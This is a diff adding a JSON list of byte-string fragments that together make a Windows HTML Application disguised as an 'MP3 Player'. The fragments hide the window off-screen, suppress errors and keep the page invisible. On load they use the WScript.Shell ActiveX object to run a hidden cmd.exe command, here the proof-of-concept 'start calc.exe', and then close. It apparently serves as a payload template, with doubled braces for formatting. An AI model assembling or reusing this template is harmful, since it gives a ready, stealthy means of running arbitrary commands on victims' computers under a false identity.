@@ -1,0 +1,7 @@
+[
+    "b'<html><head><HTA:APPLICATION ID=\"MP3Player\" APPLICATIONNAME=\"MP3 Player\" SINGLEINSTANCE=\"yes\" BORDER=\"none\" WINDOWSTATE=\"minimize\" SHOWINTASKBAR=\"no\"/><script>window.onerror = function(){return true;};</script><script>'",
+    "b'</script><script>window.resizeTo(1,1);</script><script>'",
+    "b'</script><script>window.moveTo(-2000,-2000);</script><script>'",
+    "b'</script><script>window.onload = function() {{try {{ var shell = new ActiveXObject(\"WScript.Shell\"); shell.Run(\\'cmd.exe /c start calc.exe\\', 0, false); setTimeout(function() {{ window.close(); }}, 1000); }} catch(e) {{ window.close(); }} }}</script><script>'",
+    "b'</script></head><body style=\"visibility:hidden\"></body></html>'"
+]
